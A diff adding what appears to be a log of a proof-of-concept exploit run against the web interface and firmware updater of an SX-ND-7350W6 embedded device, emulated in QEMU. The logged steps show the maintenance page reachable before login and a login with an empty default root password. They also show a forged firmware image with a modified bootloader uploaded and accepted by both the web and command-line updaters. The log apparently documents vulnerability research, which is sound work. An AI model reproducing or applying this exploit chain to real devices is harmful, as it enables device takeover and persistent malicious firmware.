@@ -1,0 +1,85 @@
+[poc] boot_progress=10 uptime=153.83
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      
+[poc] insmod mtd.ko exit=0
+[poc] /proc/mtd stand-in bind-mounted (QEMU virt has no NAND)
+dev:    size   erasesize  name
+mtd0: 002a0000 00020000 "lab:preboot"
+mtd1: 00100000 00020000 "0:APPSBL"
+mtd2: 00460000 00020000 "lab:bootconfig"
+mtd3: 03400000 00020000 "rootfs"
+mtd4: 00400000 00020000 "0:WIFIFW"
+313ae100e3088b21bceb1bc941a2e0d119d770ff1a9595ea3301f95b421b26c2  /lab/poc/forged.bin
+433fc68bd70dd68759facece6479d633a704cd74a7d2f4f618b9e2c32724127a  /lab/poc/badsum.bin
+[poc] --- 1. GET /login.htm
+[poc] curl exit=0
+HTTP/1.1 200 OK
+2
+[poc] --- 2. GET /private/mainte/firm_up_main.htm BEFORE any login
+[poc] curl exit=0
+HTTP/1.1 200 OK
+0
+	auth = 'NG';
+	if (auth == 'OK' || auth == 'SET') {
+		window.top.location.href = "/login.htm?lang=eng";
+[poc] --- 3. control: POST /index.htm with a WRONG password, before any successful login
+[poc] curl exit=0
+HTTP/1.1 200 OK
+0
+		auth = 'NG';
+		if (auth == 'BUSY')
+			getElementById("ERR_MSG").firstChild.nodeValue = "Failed to login.";
+To login again, click the [Login] button.
+[poc] --- 4. POST /index.htm  LOGIN_PASSWORD=<empty>  (default ROOT_PASSWORD is empty)
+[poc] curl exit=0
+HTTP/1.1 200 OK
+1
+cookie jar lines: 1
+[poc] --- 5. GET /private/mainte/firm_up_main.htm AFTER the empty-password login
+[poc] curl exit=0
+HTTP/1.1 200 OK
+1
+[poc] --- 6. POST /private/mainte/upload_main.htm  multipart field fileupload = forged.bin
+[poc] curl exit=0 after 40 s
+HTTP/1.1 100 Continue
+HTTP/1.1 200 OK
+Content-Length: 2853
+&nbsp;&nbsp;Updating the firmware...
+&nbsp;&nbsp;&nbsp;&nbsp;This product will automatically reboot itself, after completing the update. 
+[poc] staged by sxcgi:
+-rw-r--r--    1 root     www-data    526860 Dec 29 01:03 0:APPSBL
+-rw-r--r--    1 root     www-data   2490368 Dec 29 01:03 0:WIFIFW
+-rw-r--r--    1 root     www-data  27656192 Dec 29 01:03 rootfs
+U-Boot B09-19 POC: bootloader modified by forge_vup.py
+8a140b99bd83086e0eb025e480bfcab6b55ca44ade94ca24d8ed30774ecf3471  /tmp/firmware/0:APPSBL
+fc0a63c2658e2c3d202dec311a5d7aeda7827e7652774b143ee0559d62d4942a  /tmp/firmware/rootfs
+f321da857aa150b46ed9f315c1e22041e53206c467f2c34ed5684dc0a40055d3  /tmp/firmware/0:WIFIFW
+[poc] --- 7. CLI updater, control: badsum.bin (forged image, one data byte changed, sum16 NOT fixed)
+sxfirmparse[4212]: firm data is brocken
+sxfirmparse[4212]: cannot parse data /lab/poc/badsum.bin (-22)
+[poc] sxfirmparse exit=1 after 0 s
+ls: /tmp/fw_bad: No such file or directory
+[poc] --- 8. CLI updater (the path used by self_firmup.sh): forged.bin
+Machine:SX-ND-7350W6
+Version:9.9.9
+[poc] info exit=0
+[poc] parse exit=0 after 23 s
+-rw-r--r--    1 root     root        526860 Dec 29 01:04 0:APPSBL
+-rw-r--r--    1 root     root       2490368 Dec 29 01:04 0:WIFIFW
+-rw-r--r--    1 root     root      27656192 Dec 29 01:04 rootfs
+U-Boot B09-19 POC: bootloader modified by forge_vup.py
+[poc] --- 9. default credentials as running in the guest
+1:root::0:0:99999:7:::
+3:ROOT_PASSWORD=
+0.0.0.0:22 LISTEN
+0.0.0.0:80 LISTEN
+:::23 LISTEN
+:::22 LISTEN
+    inet 127.0.0.1/8 scope host lo
+    inet 192.168.0.10/24 brd 192.168.0.255 scope global br-lan
+    inet 10.0.2.15/24 scope global br-lan
+[poc] in-guest PoC finished; LAN-side window 100 s, then reboot
+[poc] reboot -> procd shutdown -> /etc/init.d/firmware stop
+-rw-r--r--    1 root     www-data    526860 Dec 29 01:04 0:APPSBL
+-rw-r--r--    1 root     www-data   2490368 Dec 29 01:04 0:WIFIFW
+-rw-r--r--    1 root     www-data  27656192 Dec 29 01:04 rootfs
+
